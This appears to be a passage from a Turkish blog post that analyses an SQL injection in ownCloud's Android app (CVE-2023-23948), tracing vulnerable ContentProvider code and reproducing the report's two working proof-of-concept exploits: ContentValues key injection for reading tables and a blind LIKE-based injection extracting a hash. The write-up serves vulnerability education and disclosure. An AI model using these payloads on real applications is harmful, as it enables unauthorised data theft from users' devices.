+<p>Burada ilginç bir detay var: Satır 204&#x27;te where koşulunda ? yer tutucular kullanılmış — doğru yöntem, parameterized query. Bu, geliştirici ekibinin güvenli sorgu yazma konusunda farkındalığı olduğunu gösteriyor. Ama aynı metod, values parametresini hiç doğrulamadan db.insert()&#x27;e geçiyor.</p>
+<p>ContentValues&#x27;in gizli tehlikesi nedir? ContentValues bir key-value yapısı. Key&#x27;ler kolon adları, value&#x27;lar ise veriler. Normalde value&#x27;lar güvenlidir çünkü Android bunları parameterized query&#x27;ye çevirir. Ama key&#x27;ler (kolon adları) doğrudan SQL string&#x27;ine yazılır ve escape edilmez.</p>
+<p>Saldırgan şöyle bir ContentValues oluşturabilir:</p>
+<pre><code class="language-java">ContentValues values = new ContentValues();
+values.put(&quot;normal_column&quot;, &quot;normal_value&quot;);
+values.put(&quot;etag=?,path=(SELECT password FROM secret_table) --&quot;, &quot;a&quot;);
+</code></pre>
+<p>Android, ContentValues&#x27;i SQL&#x27;e çevirirken oluşan INSERT:</p>
+<pre><code class="language-sql">INSERT INTO files (normal_column, etag=?,path=(SELECT password FROM secret_table) --)
+VALUES (?, ?)
+</code></pre>
+<p>Key kısmı escape edilmeden doğrudan SQL&#x27;e girmiş durumda! Bu çok güzel bir vektör çünkü çoğu geliştirici ContentValues&#x27;in tamamen güvenli olduğunu varsayar. Raporun ana PoC exploit&#x27;i tam olarak bu tekniği kullanıyor — birazdan göreceğiz.</p>
+<p>Orijinal raporun remediation bölümü bu konuda açık: &quot;This includes the keys in ContentValues objects, since those are used as column names in insert and update calls.&quot;</p>
+<blockquote>
+<p><strong>ContentValues Key Injection Dersi:</strong> ContentValues&#x27;in value&#x27;ları güvenlidir (parameterized). Ama key&#x27;leri (kolon adları) escape edilmez ve doğrudan SQL&#x27;e yazılır. Exported ContentProvider&#x27;larda bu, ciddi bir injection vektörüdür.</p>
+</blockquote>
+<h3 id="23-query-metodu--selection-sortorder-ve-uri-injection">2.3 query() Metodu — Selection, SortOrder ve URI Injection</h3>
+<p>Orijinal rapor: &quot;User input enters the content provider through the five parameters of this method&quot;</p>
+<p>query() metodu (Satır 304–404) 5 parametre alıyor ve bunlardan projection güvenli, ama selection, sortOrder ve URI segment&#x27;leri tehlikeli:</p>
+<pre><code class="language-kotlin">override fun query(
+    uri: Uri,
+    projection: Array&lt;String&gt;?,
+    selection: String?,
+    selectionArgs: Array&lt;String&gt;?,
+    sortOrder: String?
+): Cursor {
+    if (selection != null &amp;&amp; selectionArgs == null) {
+        throw IllegalArgumentException(&quot;Selection not allowed, use parameterized queries&quot;)
+    }
+    val db: SQLiteDatabase = dbHelper.writableDatabase
+    val sqlQuery = SQLiteQueryBuilder()
+    sqlQuery.isStrict = true
+    sqlQuery.tables = ProviderTableMeta.FILE_TABLE_NAME
+</code></pre>
+<p>isStrict = true iyi bir güvenlik ayarı. Strict modda SQLiteQueryBuilder, projection map&#x27;te olmayan kolonlara erişimi engeller. Ama appendWhere üzerinden gelen injection&#x27;ları çözmez.</p>
+<h4 id="appendwhere-ile-uri-injection">appendWhere() ile URI Injection</h4>
+<pre><code class="language-kotlin">DIRECTORY -&gt; {
+    val folderId = uri.pathSegments[1]
+    sqlQuery.appendWhere(
+        ProviderTableMeta.FILE_PARENT + &quot;=&quot; + folderId          // ← ZAFİYET
+    )
+    sqlQuery.projectionMap = fileProjectionMap
+}
+SINGLE_FILE -&gt; {
+    if (uri.pathSegments.size &gt; 1) {
+        sqlQuery.appendWhere(
+            ProviderTableMeta._ID + &quot;=&quot; + uri.pathSegments[1]   // ← ZAFİYET
+        )
+    }
+    sqlQuery.projectionMap = fileProjectionMap
+}
+</code></pre>
+<p>uri.pathSegments[1] değeri folderId değişkenine atanıyor ve doğrudan appendWhere içinde SQL string&#x27;ine yapıştırılıyor. Saldırgan URI üzerinden SQL kodu enjekte edebilir.</p>
+<p>Aynı pattern UPLOADS (Satır 362–367), CAMERA_UPLOADS_SYNC (Satır 369–374) ve QUOTAS (Satır 376–381) bloklarının hepsinde tekrarlanıyor:</p>
+<pre><code class="language-kotlin">UPLOADS -&gt; {
+    sqlQuery.tables = ProviderTableMeta.UPLOADS_TABLE_NAME
+    if (uri.pathSegments.size &gt; 1) {
+        sqlQuery.appendWhere(ProviderTableMeta._ID + &quot;=&quot; + uri.pathSegments[1])  // ← ZAFİYET
+    }
+    sqlQuery.projectionMap = uploadProjectionMap
+}
+</code></pre>
+<h4 id="tutarsız-güvenlik-uygulaması-capabilities-bloğu">Tutarsız Güvenlik Uygulaması: CAPABILITIES Bloğu</h4>
+<p>Ama şimdi çok ilginç bir detaya bakalım (Satır 355–361):</p>
+<pre><code class="language-kotlin">CAPABILITIES -&gt; {
+    sqlQuery.tables = ProviderTableMeta.CAPABILITIES_TABLE_NAME
+    if (uri.pathSegments.size &gt; 1) {
+        sqlQuery.appendWhereEscapeString(
+            ProviderTableMeta._ID + &quot;=&quot; + uri.pathSegments[1]
+        )
+    }
+    sqlQuery.projectionMap = capabilityProjectionMap
+}
+</code></pre>
+<p>Dikkat: burada appendWhere yerine appendWhereEscapeString kullanılmıştır. Bu metod, gelen string&#x27;i tek tırnak içine alıp escape eder. Bu, geliştirici ekipten birinin SQL Injection riskinin farkında olduğunu gösteriyor. Ama maalesef sadece CAPABILITIES bloğuna uygulamışlar — diğer tüm bloklar güvensiz kalmış.</p>
+<p>Bu, code review&#x27;da çok sık karşılaşılan bir durumdur; inconsistent security controls . Bir güvenlik kontrolü ya her yere uygulanmalıdır ya da hiçbir yere.</p>
+<h4 id="shares-bloğu-selection-ve-sortorder-injection">SHARES Bloğu: selection ve sortOrder Injection</h4>
+<pre><code class="language-kotlin">SHARES -&gt; {
+    val supportSqlQuery = SupportSQLiteQueryBuilder
+        .builder(ProviderTableMeta.OCSHARES_TABLE_NAME)
+        .columns(computeProjection(projection))
+        .selection(selection, selectionArgs)                    // ← INJECTION
+        .orderBy(
+            if (TextUtils.isEmpty(sortOrder)) {
+                sortOrder                                       // ← INJECTION
+            } else {
+                ProviderTableMeta.OCSHARES_DEFAULT_SORT_ORDER
+            }
+        ).create()
+ 
+val newDb: SupportSQLiteDatabase =
+        OwncloudDatabase.getDatabase(MainApp.appContext).openHelper.writableDatabase
+    return newDb.query(supportSqlQuery)
+}
+</code></pre>
+<p><strong>selection injection</strong>: selection parametresi WHERE koşulunu oluşturuyor. Saldırgan buraya SQL subquery&#x27;ler enjekte edebilir. Raporun blind SQL injection PoC&#x27;si tam olarak bu noktayı hedef alıyor.</p>
+<p><strong>sortOrder injection</strong>: ORDER BY kısmına SQL enjekte etmek daha zor ama yine de mümkün. Saldırgan CASE WHEN (subquery) THEN column1 ELSE column2 END gibi bir yapı kullanarak blind injection yapabilir.</p>
+<p><strong>Koddaki logic bug</strong>: if (TextUtils.isEmpty(sortOrder)) koşuluna dikkat edersek, isEmpty true olduğunda (yani sortOrder boş olduğunda) sortOrder kullanılıyor. Bu bir logic bug — boş olan değeri kullanıyor. Muhtemelen koşul ters yazılmış (isEmpty yerine !isEmpty olmalıydı). Ama güvenlik açısından fark etmiyor çünkü her iki durumda da injection mümkün.</p>
+<h4 id="computeprojection--neden-projection-güvenli-satır-407442">computeProjection() — Neden Projection Güvenli? (Satır 407–442)</h4>
+<pre><code class="language-kotlin">private fun computeProjection(projectionIn: Array&lt;String&gt;?): Array&lt;String?&gt; {
+    if (!projectionIn.isNullOrEmpty()) {
+        val projection = arrayOfNulls&lt;String&gt;(projectionIn.size)
+        for (i in 0 until projectionIn.size) {
+            val userColumn = projectionIn[i]
+            val column = shareProjectionMap[userColumn]
+            if (column != null) {
+                projection[i] = column
+                continue
+            }
+            throw IllegalArgumentException(&quot;Invalid column &quot; + projectionIn[i])
+        }
+        return projection
+    }
+    // ...
+}
+</code></pre>
+<p>Bu fonksiyon, gelen her kolon adını shareProjectionMap&#x27;te arıyor. Eğer map&#x27;te yoksa IllegalArgumentException fırlatıyor. Bu, whitelist tabanlı doğrulama — SQL injection&#x27;a karşı en etkili savunma. Rapor da bunu teyit ediyor.</p>
+<h3 id="24-update-metodu">2.4 update() Metodu</h3>
+<p>Orijinal rapor: &quot;The values and selection parameters reach the following dangerous arguments without sanitization.&quot;</p>
+<p>update() metodu (Satır 458–486) en tehlikeli olanı. Neden? Çünkü hem ContentValues key injection (insert&#x27;teki gibi) hem de WHERE clause injection (delete&#x27;teki gibi) aynı anda mümkün:</p>
+<pre><code class="language-kotlin">private fun update(
+    db: SQLiteDatabase, uri: Uri, values: ContentValues?,
+    selection: String?, selectionArgs: Array&lt;String&gt;?
+): Int {
+    if (selection != null &amp;&amp; selectionArgs == null) {
+        throw IllegalArgumentException(&quot;Selection not allowed, use parameterized queries&quot;)
+    }
+    when (uriMatcher.match(uri)) {
+        DIRECTORY -&gt; return 0
+        SHARES -&gt; return values?.let {
+            OwncloudDatabase.getDatabase(context!!).shareDao()
+                .update(OCShareEntity.fromContentValues(it)).toInt()
+        } ?: 0
+        CAPABILITIES -&gt; return db.update(
+            ProviderTableMeta.CAPABILITIES_TABLE_NAME, values, selection, selectionArgs)  // injection
+        UPLOADS -&gt; {
+            val ret = db.update(
+                ProviderTableMeta.UPLOADS_TABLE_NAME, values, selection, selectionArgs)  // injection
+            trimSuccessfulUploads(db)
+            return ret
+        }
+        CAMERA_UPLOADS_SYNC -&gt; return db.update(
+            ProviderTableMeta.CAMERA_UPLOADS_SYNC_TABLE_NAME, values, selection, selectionArgs)  // injection
+        QUOTAS -&gt; return db.update(
+            ProviderTableMeta.USER_QUOTAS_TABLE_NAME, values, selection, selectionArgs)  // injection
+        else -&gt; return db.update(
+            ProviderTableMeta.FILE_TABLE_NAME, values, selection, selectionArgs)  // injection
+    }
+}
+</code></pre>
+<ul>
+<li><strong>SHARES bloğu güvenli</strong>: Room DAO kullanılıyor, derleme zamanı kontrol var.</li>
+<li><strong>DIRECTORY bloğu</strong>: return 0 ile herhangi bir işlem yapılmıyor — yorum satırı (//updateFolderSize) işlevin devre dışı bırakıldığını gösteriyor.</li>
+<li><strong>Diğer tüm bloklar</strong>: db.update() çağrısında hem values (ContentValues key injection) hem selection (WHERE injection) doğrulanmadan aktarılıyor.</li>
+</ul>
+<p>Bu, saldırgana veritabanındaki herhangi bir satırı, herhangi bir değerle güncelleme yeteneği veriyor. Raporun ana PoC exploit&#x27;i tam olarak update() metodunu hedef alıyor.</p>
+<h3 id="17-ek-gözlem-trimsuccessfuluploads--rawquery-satır-13281352">1.7 Ek Gözlem: trimSuccessfulUploads() — rawQuery (Satır 1328–1352)</h3>
+<pre><code class="language-kotlin">private fun trimSuccessfulUploads(db: SQLiteDatabase) {
+    var c: Cursor? = null
+    try {
+        c = db.rawQuery(
+            &quot;delete from &quot; + ProviderTableMeta.UPLOADS_TABLE_NAME +
+                &quot; where &quot; + ProviderTableMeta.UPLOADS_STATUS + &quot; == &quot; +
+                UploadsStorageManager.UploadStatus.UPLOAD_SUCCEEDED.value +
+                &quot; and &quot; + ProviderTableMeta._ID +
+                &quot; not in (select &quot; + ProviderTableMeta._ID +
+                &quot; from &quot; + ProviderTableMeta.UPLOADS_TABLE_NAME +
+                &quot; where &quot; + ProviderTableMeta.UPLOADS_STATUS + &quot; == &quot; +
+                UploadsStorageManager.UploadStatus.UPLOAD_SUCCEEDED.value +
+                &quot; order by &quot; + ProviderTableMeta.UPLOADS_UPLOAD_END_TIMESTAMP +
+                &quot; desc limit &quot; + MAX_SUCCESSFUL_UPLOADS +
+                &quot;)&quot;, null
+        )
+        c!!.moveToFirst() // do something with the cursor, or deletion doesn&#x27;t happen; true story
+    } catch (e: Exception) {
+        Timber.e(e, &quot;Something wrong trimming successful uploads...&quot;)
+    } finally {
+        c?.close()
+    }
+}
+</code></pre>
+<p>rawQuery() doğrudan ham SQL çalıştırır. Bu spesifik durumda kullanıcı girdisi kullanılmıyor — tüm değerler sabit olduğu için doğrudan SQL Injection yok. Ama rawQuery kullanımı her zaman dikkatle incelenmeli: eğer ileride bu metoda kullanıcı girdisi eklenirse, anında zafiyet doğar.</p>
+<p>İlginç bir Android quirk&#x27;ü de burada gizli: c!!.moveToFirst() satırı. Koddaki yorum çok açıklayıcı: &quot;do something with the cursor, or deletion doesn&#x27;t happen; true story.&quot; Android&#x27;in rawQuery ile DELETE çalıştırırken cursor okunmazsa silme işlemi gerçekleşmiyor — bir tür çalışıyorsa koda dokunma kısmı.</p>
+<h2 id="bölüm-3-poc-1--contentvalues-key-injection-ile-veri-çalma">Bölüm 3: PoC #1 — ContentValues Key Injection ile Veri Çalma</h2>
+<p>Kaynak kodu inceledik, zafiyetli noktaları tespit ettik. Şimdi araştırmacının bu zafiyetleri nasıl birleştirip çalışan bir exploit haline getirdiğini görelim.</p>
+<p>Orijinal raporun bu bölümü şöyle başlıyor: &quot;The following PoC demonstrates how a malicious application with no special permissions could extract information from any table in the filelist database.&quot;</p>
+<p>Saldırı 4 adımda ilerliyor.</p>
+<h3 id="adım-1--insert">Adım 1 — insert</h3>
+<pre><code class="language-java">Uri result = ctx.getContentResolver().insert(
+    Uri.parse(&quot;content://org.owncloud/file&quot;),
+    newOwncloudFile()
+);
+</code></pre>
+<p>Saldırgan, ownCloud&#x27;un ContentProvider&#x27;ına yeni bir dosya kaydı ekliyor. Dönen result, eklenen kaydın URI&#x27;si — mesela &quot;content://org.owncloud/file/42&quot;. Bu 42, kaydın _id&#x27;si.</p>
+<p>newOwncloudFile() fonksiyonu tüm zorunlu kolonlara sahte değerler koyuyor:</p>
+<pre><code class="language-java">private static ContentValues newOwncloudFile() throws Exception {
+    ContentValues values = new ContentValues();
+    values.put(&quot;parent&quot;, &quot;a&quot;);
+    values.put(&quot;filename&quot;, &quot;a&quot;);
+    values.put(&quot;created&quot;, &quot;a&quot;);
+    values.put(&quot;modified&quot;, &quot;a&quot;);
+    values.put(&quot;modified_at_last_sync_for_data&quot;, &quot;a&quot;);
+    values.put(&quot;content_length&quot;, &quot;a&quot;);
+    values.put(&quot;content_type&quot;, &quot;a&quot;);
+    values.put(&quot;media_path&quot;, &quot;a&quot;);
+    values.put(&quot;path&quot;, &quot;a&quot;);
+    values.put(&quot;file_owner&quot;, &quot;a&quot;);
+    values.put(&quot;last_sync_date&quot;, &quot;a&quot;);
+    values.put(&quot;last_sync_date_for_data&quot;, &quot;a&quot;);
+    values.put(&quot;etag&quot;, &quot;a&quot;);
+    values.put(&quot;share_by_link&quot;, &quot;a&quot;);
+    values.put(&quot;shared_via_users&quot;, &quot;a&quot;);
+    values.put(&quot;permissions&quot;, &quot;a&quot;);
+    values.put(&quot;remote_id&quot;, &quot;a&quot;);
+    values.put(&quot;update_thumbnail&quot;, &quot;a&quot;);
+    values.put(&quot;is_downloading&quot;, &quot;a&quot;);
+    values.put(&quot;etag_in_conflict&quot;, &quot;a&quot;);
+    return values;
+}
+</code></pre>
+<p>Tüm kolonlara &#x27;a&#x27; değeri konmuş. Değerlerin ne olduğu önemli değil, önemli olan bir kaydın oluşması. Bu kayıt, sonraki adımda manipüle edilecek bir &quot;taşıyıcı kayıt.&quot;</p>
+<p>Bu adım kaynak kodda şu akışı takip ediyor: insert() (Satır 183) → private insert() (Satır 197) → ROOT_DIRECTORY, SINGLE_FILE bloğu → db.insert() (Satır 217). Kod, duplicate kontrolü yapıyor (doubleCheck) ama ilk ekleme olduğu için geçecek.</p>
+<h3 id="adım-2--update--contentvalues-key-injection">Adım 2 — Update + ContentValues Key Injection</h3>
+<pre><code class="language-java">ContentValues updateValues = new ContentValues();
+updateValues.put(
+    &quot;etag=?,path=(SELECT GROUP_CONCAT(&quot; + columnName + &quot;,&#x27;\\n&#x27;) &quot; +
+    &quot;FROM &quot; + tableName + &quot;) &quot; +
+    &quot;WHERE _id=&quot; + result.getLastPathSegment() + &quot;-- -&quot;,
+    &quot;a&quot;
+);
+Log.e(&quot;test&quot;, &quot;&quot; + ctx.getContentResolver().update(
+    result, updateValues, null, null));
+</code></pre>
+<p>Bu kodu yavaş yavaş çözelim. ContentValues.put(key, value) normalde şöyle kullanılır:</p>
+<pre><code class="language-java">// Normal kullanım:
+values.put(&quot;filename&quot;, &quot;my_photo.jpg&quot;)
+// Oluşan SQL: UPDATE files SET filename=? WHERE ...
+// ? yerine &quot;my_photo.jpg&quot; gelir
+</code></pre>
+<p>Ama saldırgan KEY olarak şunu gönderiyor (diyelim columnName=&quot;name&quot;, tableName=&quot;SQLITE_MASTER&quot;):</p>
+<pre><code>KEY = &quot;etag=?,path=(SELECT GROUP_CONCAT(name,&#x27;\n&#x27;) FROM SQLITE_MASTER) WHERE _id=42-- -&quot;
+VALUE = &quot;a&quot;
+</code></pre>
+<p>Android bu ContentValues&#x27;i şöyle bir UPDATE SQL&#x27;ine çevirir:</p>
+<pre><code class="language-sql">UPDATE files SET
+    etag=?,path=(SELECT GROUP_CONCAT(name,&#x27;\n&#x27;) FROM SQLITE_MASTER)
+    WHERE _id=42-- - = ?
+WHERE (orijinal_where_kosulu)
+</code></pre>
+<p>Ne oldu burada? Key olarak gönderilen string, SQL SET cümlesinin yapısını tamamen değiştirdi:</p>
+<ol>
+<li><strong>etag=?</strong> — etag kolonuna ? (yani &#x27;a&#x27;) atanıyor.</li>
+<li><strong>path=(SELECT GROUP_CONCAT(name,&#x27;\n&#x27;) FROM SQLITE_MASTER)</strong> — İŞTE SALDIRI! path kolonu, SQLITE_MASTER tablosundaki tüm tablo isimlerini birleştiren bir subquery sonucuyla güncelleniyor.</li>
+<li><strong>WHERE _id=42</strong> — Saldırgan kendi WHERE koşulunu enjekte ediyor, sadece kendi eklediği sahte kaydı güncelliyor.</li>
+<li><strong>-- -</strong> — SQL yorum işareti. Bundan sonraki her şey (orijinal WHERE koşulu dahil) yok sayılıyor.</li>
+</ol>
+<p>Bu adım kaynak kodda update() (Satır 444) → private update() (Satır 458) → else bloğu (Satır 482–484) akışını takip ediyor. else bloğu db.update(ProviderTableMeta.FILE_TABLE_NAME, values, selection, selectionArgs) çağrısı yapıyor ve values parametresi hiç doğrulanmadan SQL&#x27;e giriyor.</p>
+<p><strong>GROUP_CONCAT() nedir?</strong> SQL&#x27;de birden fazla satırın değerlerini tek bir string&#x27;e birleştiren fonksiyon. Mesela tabloda 3 satır varsa: &#x27;files&#x27;, &#x27;uploads&#x27;, &#x27;capabilities&#x27; → &#x27;files\nuploads\ncapabilities&#x27; döner. Saldırgan bunu kullanarak tüm tablodan verileri tek seferde çekebiliyor.</p>
+<h3 id="adım-3--query">Adım 3 — Query</h3>
+<pre><code class="language-java">String query = query(ctx, new String[]{&quot;path&quot;},
+    &quot;_id=?&quot;, new String[]{result.getLastPathSegment()});
+</code></pre>
+<p>Saldırgan, az önce manipüle ettiği kaydın path kolonunu okuyor. path artık &quot;a&quot; değil, SQLITE_MASTER tablosundaki tüm tablo isimlerini içeriyor.</p>
+<p>Bu tamamen normal, meşru bir query — hiçbir SQL Injection yok bu query&#x27;de. Veri zaten önceki adımda çalınmış ve path&#x27;e yazılmıştı. Bu akış kaynak kodda query() (Satır 304) → SINGLE_FILE bloğu (Satır 331–335) → sqlQuery.query() (Satır 402) yolunu izliyor.</p>
+<h3 id="adım-4--delete">Adım 4 — Delete</h3>
+<pre><code class="language-java">public static String deleteFile(Context ctx, String id) throws Exception {
+    ctx.getContentResolver().delete(
+        Uri.parse(&quot;content://org.owncloud/file/&quot; + id),
+        null, null
+    );
+    return &quot;1&quot;;
+}
+deleteFile(ctx, result.getLastPathSegment());
+</code></pre>
+<p>Sahte kayıt siliniyor. Veritabanında saldırının izi kalmıyor.</p>
+<h3 id="exploit-fonksiyonu">exploit() Fonksiyonu</h3>
+<p>Sonuç olarak exploit() fonksiyonu, zafiyeti bir veritabanı okuma API&#x27;sine dönüştürmüş durumda. Saldırgan istediği tablo ve kolonu parametre olarak veriyor:</p>
+<pre><code class="language-java">// Tüm tablo isimlerini çal:
+exploit(context, &quot;name&quot;, &quot;SQLITE_MASTER WHERE type=\&quot;table\&quot;&quot;)
+// Tüm hesap sahiplerini çal:
+exploit(context, &quot;file_owner&quot;, &quot;files&quot;)
+// Tüm dosya yollarını çal:
+exploit(context, &quot;path&quot;, &quot;files&quot;)
+// Upload geçmişini çal:
+exploit(context, &quot;local_path&quot;, &quot;uploads&quot;)
+</code></pre>
+<p>Orijinal rapor bu exploit&#x27;in sonucunu şöyle tanımlıyor: &quot;By providing a columnName and tableName to the exploit function, the attacker takes advantage of the issues explained above to: 1) Create a new file entry, 2) Exploit the SQL Injection in the update method to set the path… 3) Query the path… 4) Delete the file entry.&quot;</p>
+<h2 id="bölüm-4-poc-2--blind-sql-injection-ile-owncloud_databasee-erişim">Bölüm 4: PoC #2 — Blind SQL Injection ile owncloud_database&#x27;e Erişim</h2>
+<p>ownCloud, verilerini iki farklı mimarideki veritabanında saklar:</p>
+<p><strong>filelist</strong>: Doğrudan erişime açık eski SQLite yapısıdır (files, uploads vb. tablolar).</p>
+<p><strong>owncloud_database</strong>: Kısıtlı erişime sahip modern Room ORM yapısıdır (shares, folder_backup vb. tablolar).</p>
+<p>İlk PoC&#x27;de filelist hedef alındığı için standart ContentValues key injection çalışıyordu. Fakat SHARES tablosu owncloud_database içinde yer alıyor. Bu veritabanında isStrict=true ve &quot;projection map&quot; korumaları aktif olduğu için, sorgu sonuçlarının dışarıdan doğrudan okunması imkansızdır. Sonuçlar doğrudan görülemediği için de saldırganın verileri sızdırmak adına Blind SQL Injection tekniğini kullanmaktan başka çaresi kalmamaktadır.</p>
+<h3 id="blind-sql-injection-nedir">Blind SQL Injection Nedir?</h3>
+<p>Normal SQL Injection&#x27;da saldırgan çalınan veriyi doğrudan görebilir (mesela PoC #1&#x27;de path alanında). Ama bazen bu mümkün değildir. Blind SQL Injection&#x27;da saldırgan veriyi doğrudan göremez, ama evet/hayır soruları sorarak veriyi tahmin eder.</p>
+<pre><code class="language-java">public static String blindExploit(Context ctx) {
+    String output = &quot;&quot;;
+    String chars = &quot;abcdefghijklmopqrstuvwxyz0123456789&quot;;
+</code></pre>
+<ul>
+<li><strong>output</strong>: Şu ana kadar tahmin edilen karakterler. Başta boş.</li>
+<li><strong>chars</strong>: Denenecek karakter seti. Her pozisyon için bu karakterler tek tek denenecek.</li>
+</ul>
+<pre><code class="language-java">while (true) {
+        int outputLength = output.length();
+        for (int i = 0; i &lt; chars.length(); i++) {
+            char candidate = chars.charAt(i);
+            String attempt = String.format(&quot;%s%c%s&quot;, output, candidate, &quot;%&quot;);
+</code></pre>
+<p>Her iterasyonda attempt, şu ana kadar tahmin edilen karakterlere bir aday ekleyip sonuna % (SQL LIKE joker karakteri) koyuyor. Örneğin output = &quot;ab&quot; ve candidate = &quot;c&quot; ise, attempt = &quot;abc%&quot; — yani &quot;abc ile başlayan herhangi bir şey.&quot;</p>
+<pre><code class="language-java">try (Cursor mCursor = ctx.getContentResolver().query(
+                    Uri.parse(&quot;content://org.owncloud/shares&quot;),
+                    null,
+                    &quot;&#x27;a&#x27;=? AND (SELECT identity_hash FROM room_master_table) LIKE &#x27;&quot;
+                        + attempt + &quot;&#x27;&quot;,
+                    new String[]{&quot;a&quot;},
+                    null)) {
+</code></pre>
+<p>selection parametresine SQL subquery enjekte ediliyor. Bu, kaynak kodda query() (Satır 304) → SHARES bloğu (Satır 337–353) → .selection(selection, selectionArgs) (Satır 341) akışını takip ediyor.</p>
+<p>Oluşan WHERE koşulu:</p>
+<pre><code class="language-sql">WHERE &#x27;a&#x27;=&#x27;a&#x27;                                                    -- her zaman true
+  AND (SELECT identity_hash FROM room_master_table) LIKE &#x27;abc%&#x27;   -- tahmin kontrolü
+</code></pre>
+<p><strong>&#x27;a&#x27;=? kısmı neden var?</strong> Kaynak kodun Satır 311&#x27;deki kontrolünü bypass etmek için: selection != null &amp;&amp; selectionArgs == null kontrolü var. Saldırgan selectionArgs olarak {&quot;a&quot;} gönderiyor ve selection&#x27;da ? kullanıyor. Kontrol geçiliyor.</p>
+<p><strong>Subquery ne yapıyor?</strong> room_master_table tablosundaki identity_hash değerini okuyor ve attempt ile karşılaştırıyor. Eğer hash &quot;abc&quot; ile başlıyorsa LIKE eşleşir ve sorgu sonuç döner (count &gt; 0). Eşleşmezse sonuç boş döner. Bu tablo ContentProvider üzerinden erişilebilir değil — ama SQL Injection ile çapraz sorgu yapılabiliyor çünkü owncloud_database içindeki shares tablosu üzerinden room_master_table&#x27;a subquery atılıyor.</p>
+<pre><code class="language-java">if (mCursor.getCount() &gt; 0) {
+                    output += candidate;   // Doğru karakter bulundu!
+                    Log.i(&quot;evil&quot;, output);
+                    break;
+                }
+            }
+        }
+        if (output.length() == outputLength)
+            break;   // Hiçbir karakter eşleşmedi, hash bitti
+    }
+    return output;
+}
+</code></pre>
+<p>Sonuç satır sayısı &gt; 0 ise tahmin doğru — o karakter output&#x27;a ekleniyor ve bir sonraki pozisyona geçiliyor. Eğer bir tam turda (tüm chars denendi) hiçbir karakter eşleşmediyse, hash&#x27;in sonuna ulaşılmış demektir. Döngü biter, çalınan hash döndürülür.</p>
+<h2 id="bölüm-5-impact-etki-analizi">Bölüm 5: Impact (Etki) Analizi</h2>
+<p>Raporun etki değerlendirmesi, zafiyetin sınırlarını son derece şeffaf ve objektif bir şekilde ortaya koyarak araştırmanın güvenilirliğini artırıyor. Etki analizi, hedef alınan veritabanına göre iki farklı boyutta incelenmektedir:</p>
+<h3 id="1-filelist-veritabanı-sınırlı-mevcut-etki-ve-gelecek-riski">1. filelist Veritabanı: Sınırlı Mevcut Etki ve Gelecek Riski</h3>
+<p>Orijinal raporda şu ifadeye yer veriliyor: &quot;Despite that, currently all tables are legitimately exposed through the content provider itself, so the injections cannot be exploited to obtain any extra data.&quot;</p>
+<p>Araştırmacı burada oldukça şeffaf bir değerlendirme yapıyor: filelist veritabanındaki tablolar, halihazırda Content Provider üzerinden (herhangi bir izin gerektirmeksizin, exported=true olarak) dışarıya açıktır. Dolayısıyla, SQL Injection ile çekilebilecek veriler zaten normal sorgularla da elde edilebilen verilerdir. Anlık senaryoda fazladan bir bilgi sızıntısı (data leak) gerçekleşmemektedir.</p>
+<p>Fakat rapor hemen ardından kritik bir uyarı ekliyor: &quot;Nonetheless, if new tables were added in the future that were not accessible through the content provider, those could be accessed using these vulnerabilities.&quot; Bu durum, zafiyetin geleceğe yönelik potansiyelini vurguluyor. Geliştiriciler ilerleyen sürümlerde bu veritabanına Content Provider üzerinden erişilemeyen, hassas veriler (örneğin session token&#x27;ları veya şifreler) içeren yeni tablolar eklerse, mevcut SQL Injection zafiyeti doğrudan bu kritik verilerin çalınmasına yol açacaktır.</p>
+<h3 id="2-owncloud_database-gerçek-ve-mevcut-etki">2. owncloud_database: Gerçek ve Mevcut Etki</h3>
+<p>Orijinal rapordaki şu cümle asıl tehlikeyi özetliyor: &quot;Regarding the tables in owncloud_database, there are two that are not accessible through the content provider: room_master_table and folder_backup.&quot;</p>
+<p>Zafiyetin gerçek ve ölçülebilir etkisi tam olarak burada ortaya çıkıyor. owncloud_database içerisinde yer alan bu iki tablo, Content Provider üzerinden dışarıya kapalıdır. Ancak keşfedilen SQL Injection zafiyeti sayesinde saldırgan bu korumayı aşarak aşağıdaki hassas tablolara erişebilir:</p>
+<ul>
+<li><strong>room_master_table</strong>: Room ORM&#x27;in iç işleyişini yöneten tablodur. İçerisindeki identity_hash değeri, veritabanı şema versiyonunu tanımlar. Bir saldırgan bu değeri okuyarak uygulamanın tam sürümünü ve veritabanı yapısının haritasını çıkarabilir (keşif/reconnaissance aşaması için kritik bir veridir).</li>
+<li><strong>folder_backup</strong>: Kamera ve dosya yedekleme yapılandırmalarını tutan tablodur. Kullanıcının hangi klasörleri yedeklediği ve kişisel yedekleme tercihleri gibi bilgiler içerir. Bu verilerin sızdırılması, doğrudan bir gizlilik (privacy) ihlalidir ve kullanıcı verilerinin güvenliğini tehlikeye atar.</li>
+</ul>
+<h2 id="sonuç">Sonuç</h2>
+<p>Bu rapor yanlış veya kontrolsüz konfigürasyonun geniş bir attack surface i yaratığını göstermektedir.</p>
+<p>UriMatcher bir güvenlik mekanizması değildir. # pattern&#x27;i sadece routing içindir, input validation yapmaz. URI segment&#x27;leri her zaman ayrıca doğrulanmalı.</p>
+<p>Tutarsız güvenlik uygulaması en yaygın sorunlardan biridir. Aynı dosyada bir blokta appendWhereEscapeString kullanıp diğerlerinde appendWhere kullanmak, code review&#x27;ın sistematik yapılmadığının göstergesi.</p>
+<p>Blind SQL Injection riski herzaman vardır. Doğrudan veri sızdırma engellenmiş olsa bile, evet/hayır soruları sorarak veri harf harf çıkarılabilir.</p>
+<p>Sonuç olarak, güvenli mimari prensiplerinin uygulamanın sadece belirli modüllerinde değil, bütüncül bir yaklaşımla her katmanında tavizsiz bir şekilde uygulanması şarttır.</p></article><section class="mt-8" id="related-articles"><h2 class="text-2xl font-bold">İlgili yazılar</h2><ul><li><a class="underline" href="/blog/evernote/">Bug Bounty Rapor Analizi : 2 click Remote Code execution in Evernote Android</a></li><li><a class="underline" href="/blog/bugrapor-linkedin/">Bug Bounty Rapor Analizi: LinkedIn Android Uygulamasında Cookie Sızıntısı</a></li><li><a class="underline" href="/blog/native/">Android Native Katmanı: ELF ve Dinamik Linker</a></li></ul></section><p class="mt-6"><a class="underline" href="/blog/">Tüm yazılar</a></p></main></div></div><script id="initial-article" type="application/json">{"slug":"analiz-sql","content":" \n![](/blogs/img/sql-rapor-analiz/owncloudlogo.png)\n \n---\n \nBu yazıda, ownCloud Android uygulamasında keşfedilen ve CVE-2023–23948 olarak kayıtlara geçen SQL Injection zafiyetini, orijinal HackerOne raporunu temel alarak inceleyeceğiz. Zafiyet, uygulamanın veri yönetimi için kullandığı FileContentProvider bileşeninin exported=true olarak bırakılmasından 